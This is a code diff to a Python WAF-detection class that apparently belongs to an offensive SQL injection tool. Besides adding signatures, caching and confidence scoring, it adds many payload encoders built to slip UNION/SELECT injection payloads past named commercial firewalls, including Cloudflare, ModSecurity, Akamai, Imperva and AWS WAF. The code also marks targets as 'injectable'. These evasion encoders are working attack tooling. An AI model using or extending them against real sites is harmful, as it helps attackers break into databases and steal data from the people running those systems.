@@ -26,6 +26,7 @@ class ProtectionInfo:
     risk_level: str = "unknown"  # low, medium, high, extreme
     injectable: bool = True
     bypass_hints: List[str] = field(default_factory=list)
+    confidence: float = 0.0  # 0.0-1.0 detection confidence
 
 
 class WAFDetector:
@@ -274,9 +275,11 @@ class WAFDetector:
             "risk": "high",
         },
         "Sophos UTM": {
-            "headers": {},
+            "headers": {
+                "server": re.compile(r"Sophos", re.I),
+            },
             "body": [
-                re.compile(r"Sophos", re.I),
+                re.compile(r"Sophos\s+UTM|Sophos\s+Web\s+Protection|Sophos\s+Firewall", re.I),
             ],
             "cookies": [],
             "risk": "high",
@@ -353,11 +356,13 @@ class WAFDetector:
             "risk": "extreme",
         },
         "Shape Security": {
-            "headers": {},
+            "headers": {
+                "x-powered-by": re.compile(r"Shape", re.I),
+            },
             "body": [
-                re.compile(r"shape", re.I),
+                re.compile(r"shapeSecurity|shape[_-]?defense|f5[_-]?shape|_imp_apg_r_", re.I),
             ],
-            "cookies": [],
+            "cookies": [re.compile(r"_imp_apg_r_|TSPD_101|TS[a-f0-9]{8}", re.I)],
             "risk": "extreme",
         },
         "Distil Networks": {
@@ -481,6 +486,9 @@ class WAFDetector:
         self.timeout = timeout
         self.max_concurrent = max_concurrent
         self.semaphore = asyncio.Semaphore(max_concurrent)
+        # Per-domain WAF cache: domain → (ProtectionInfo, timestamp)
+        self._domain_cache: Dict[str, tuple] = {}
+        self._cache_ttl = 600  # 10 minutes
 
     async def detect(self, url: str, session: aiohttp.ClientSession = None,
                      proxy: str = None,
@@ -501,6 +509,23 @@ class WAFDetector:
         """
         info = ProtectionInfo(url=url)
         own_session = False
+        
+        # Per-domain cache check
+        try:
+            from urllib.parse import urlparse as _up
+            _domain = _up(url).netloc.lower()
+            _cached = self._domain_cache.get(_domain)
+            if _cached:
+                _cached_info, _cached_ts = _cached
+                import time as _t
+                if _t.monotonic() - _cached_ts < self._cache_ttl:
+                    # Clone cached result with updated URL
+                    import copy
+                    cached_result = copy.copy(_cached_info)
+                    cached_result.url = url
+                    return cached_result
+        except Exception:
+            _domain = ""
         
         try:
             # v7.0 E.4: Use cached response if available (avoids duplicate fetch)
@@ -527,13 +552,16 @@ class WAFDetector:
                         body = await resp.text(errors="ignore")
                         cookies_str = "; ".join(f"{k}={v.value}" for k, v in resp.cookies.items())
                     
-            # Detect WAF/CDN/Bot protection
+            # Detect WAF/CDN/Bot protection with confidence scoring
             max_risk = "low"
             detected = []
+            confidence_scores: Dict[str, float] = {}
             
             for waf_name, sigs in self.WAF_SIGNATURES.items():
-                if self._match_signatures(headers, body, cookies_str, sigs):
+                score = self._match_signatures_scored(headers, body, cookies_str, sigs)
+                if score > 0:
                     detected.append(waf_name)
+                    confidence_scores[waf_name] = min(score, 1.0)
                     risk = sigs.get("risk", "medium")
                     if self.RISK_WEIGHTS.get(risk, 0) > self.RISK_WEIGHTS.get(max_risk, 0):
                         max_risk = risk
@@ -574,11 +602,23 @@ class WAFDetector:
             # Set risk level
             info.risk_level = max_risk
             
+            # Set confidence (highest confidence among detected WAF/bot protections)
+            waf_key = info.waf or info.bot_protection
+            if waf_key and waf_key in confidence_scores:
+                info.confidence = confidence_scores[waf_key]
+            elif confidence_scores:
+                info.confidence = max(confidence_scores.values())
+            
             # Determine injectability
             info.injectable = max_risk in ("low", "medium")
             
             # Add bypass hints
             info.bypass_hints = self._get_bypass_hints(info)
+            
+            # Cache result per domain
+            if _domain:
+                import time as _t
+                self._domain_cache[_domain] = (info, _t.monotonic())
                     
         except asyncio.TimeoutError:
             info.risk_level = "unknown"
@@ -617,6 +657,46 @@ class WAFDetector:
                 return True
         
         return False
+
+    def _match_signatures_scored(self, headers: Dict, body: str, cookies: str, sigs: Dict) -> float:
+        """Return confidence score 0.0-1.0 based on how many signature types match.
+        
+        Weights: headers=0.5 (most reliable), cookies=0.3, body=0.2 (most prone to FP).
+        Multiple matches within a category increase confidence.
+        """
+        score = 0.0
+        
+        # Header matches (strongest signal: 0.5 for first match, +0.1 per extra)
+        header_hits = 0
+        for header_name, pattern in sigs.get("headers", {}).items():
+            header_val = headers.get(header_name, "")
+            if not header_val:
+                for k, v in headers.items():
+                    if k.lower() == header_name.lower():
+                        header_val = v
+                        break
+            if header_val and pattern.search(str(header_val)):
+                header_hits += 1
+        if header_hits:
+            score += 0.5 + min(header_hits - 1, 3) * 0.1
+        
+        # Cookie matches (moderate signal: 0.3)
+        cookie_hits = 0
+        for pattern in sigs.get("cookies", []):
+            if cookies and pattern.search(cookies):
+                cookie_hits += 1
+        if cookie_hits:
+            score += 0.3
+        
+        # Body matches (weakest signal: 0.2 for first, +0.05 per extra)
+        body_hits = 0
+        for pattern in sigs.get("body", []):
+            if body and pattern.search(body):
+                body_hits += 1
+        if body_hits:
+            score += 0.2 + min(body_hits - 1, 3) * 0.05
+        
+        return score
 
     def _get_bypass_hints(self, info: ProtectionInfo) -> List[str]:
         """Generate bypass hints based on detected protections."""
@@ -683,32 +763,84 @@ class WAFDetector:
         
         encoders = {
             "Cloudflare": [
+                # Classic CF bypasses
                 lambda p: p.replace("UNION", "UNI%0AON").replace("SELECT", "SEL%0AECT"),
                 lambda p: p.replace(" ", "%09"),
                 lambda p: p.replace("'", "%EF%BC%87"),
                 lambda p: _re.sub(r'UNION\s+SELECT', 'UNION%23%0ASELECT', p, flags=_re.I),
+                # 2025 CF bypasses
+                lambda p: p.replace(" ", "%0c"),  # Form feed as space
+                lambda p: p.replace("UNION", "%55NION").replace("SELECT", "%53ELECT"),  # Hex first char
+                lambda p: _re.sub(r'(UNION|SELECT|AND|OR)', lambda m: ''.join(
+                    c.upper() if i % 2 else c.lower() for i, c in enumerate(m.group())), p, flags=_re.I),
+                lambda p: p.replace("SELECT", "/*!12345SELECT*/").replace("UNION", "/*!12345UNION*/"),
+                # Chunked transfer encoding bypass
+                lambda p: p.replace("UNION SELECT", "UNION%a0SELECT"),  # Non-breaking space
             ],
             "ModSecurity": [
                 lambda p: p.replace("UNION", "/*!50000UNION*/").replace("SELECT", "/*!50000SELECT*/"),
                 lambda p: p.replace(" ", "/**/"),
                 lambda p: _re.sub(r'(AND|OR)', lambda m: f'/*!{m.group()}*/', p, flags=_re.I),
+                # 2025 ModSec CRS bypasses
+                lambda p: p.replace("UNION SELECT", "UNION%23%0a%23%0aSELECT"),  # Double comment+newline
+                lambda p: p.replace("'", "\\\\x27"),  # Hex escape
+                lambda p: p.replace("UNION", "UnIoN%23%0A-- -").replace("SELECT", "%0ASELECT"),
+                lambda p: p.replace(" ", "/*!*/"),  # Conditional comment as space
+                lambda p: _re.sub(r"'", chr(0xbf) + chr(0x27), p),  # GBK multibyte bypass
             ],
             "Wordfence": [
                 lambda p: p.replace("UNION SELECT", "UNION%23%0ASELECT"),
                 lambda p: p.replace(" ", "/**_**/"),
                 lambda p: p.replace("AND", "&&").replace("OR", "||"),
+                # 2025 Wordfence bypasses
+                lambda p: p.replace("UNION", "UNI%ef%bc%afN").replace("SELECT", "SEL%ef%bc%a5CT"),
+                lambda p: p.replace("'", "%%2727"),  # Double-encoded
+                lambda p: p.replace("UNION SELECT", "/*!00000UNION*//*!00000SELECT*/"),
             ],
             "Sucuri": [
                 lambda p: p.replace("UNION", "UNI%0BON").replace("SELECT", "SE%0BLECT"),
                 lambda p: p.replace(" ", chr(0x0a)),
+                # 2025 Sucuri bypasses
+                lambda p: p.replace("UNION", "UNI\x0cON").replace("SELECT", "SEL\x0cECT"),
+                lambda p: p.replace("'", "%c0%a7"),  # Overlong UTF-8
+                lambda p: _re.sub(r'(UNION|SELECT)', lambda m: ''.join(
+                    f'%{ord(c):02x}' if i == 0 else c for i, c in enumerate(m.group())), p, flags=_re.I),
             ],
             "AWS WAF": [
                 lambda p: p.replace("UNION", "UNION%23%0a").replace("SELECT", "SELECT%23%0a"),
                 lambda p: p.replace(" ", "%0c"),
+                # 2025 AWS WAF bypasses
+                lambda p: p.replace("UNION SELECT", "UNI%ef%bc%afN%0aSELECT"),
+                lambda p: p.replace("'", "%27%00"),  # Null byte suffix
+                lambda p: p.replace("AND", "AN%00D").replace("OR", "O%00R"),
+                lambda p: p.replace("UNION", "U%4eION").replace("SELECT", "S%45LECT"),  # Hex in keywords
             ],
             "F5 BIG-IP ASM": [
                 lambda p: p.replace("'", "%c0%a7"),
                 lambda p: p.replace("SELECT", "SeLeCt").replace("UNION", "UnIoN"),
+                # 2025 F5 bypasses
+                lambda p: p.replace(" ", "%01"),  # SOH as space
+                lambda p: p.replace("UNION", "UN%49ON").replace("SELECT", "SE%4cECT"),
+                lambda p: _re.sub(r'(UNION|SELECT)', lambda m: '/*!50000' + m.group() + '*/', p, flags=_re.I),
+            ],
+            "Incapsula/Imperva": [
+                # 2025 Imperva bypasses
+                lambda p: p.replace("UNION SELECT", "UNION%23%0a%0dSELECT"),
+                lambda p: p.replace("'", "%ef%bc%87"),  # Fullwidth apostrophe
+                lambda p: p.replace(" ", "%0b"),  # Vertical tab
+                lambda p: p.replace("AND", "%26%26").replace("OR", "%7c%7c"),
+            ],
+            "Akamai": [
+                # 2025 Akamai-specific bypasses
+                lambda p: p.replace("UNION", "UN%e2%80%8bION").replace("SELECT", "SEL%e2%80%8bECT"),  # Zero-width space
+                lambda p: p.replace(" ", "%c2%a0"),  # NBSP
+                lambda p: p.replace("'", "%ef%bc%87"),
+                lambda p: p.replace("UNION SELECT", "UNION%09%09SELECT"),
+            ],
+            "Barracuda": [
+                lambda p: p.replace("'", "%%2527"),  # Triple-encoded
+                lambda p: p.replace(" ", "%0a"),
+                lambda p: p.replace("UNION SELECT", "UNION/*&a=*/SELECT"),  # HPP in comment
             ],
         }
         
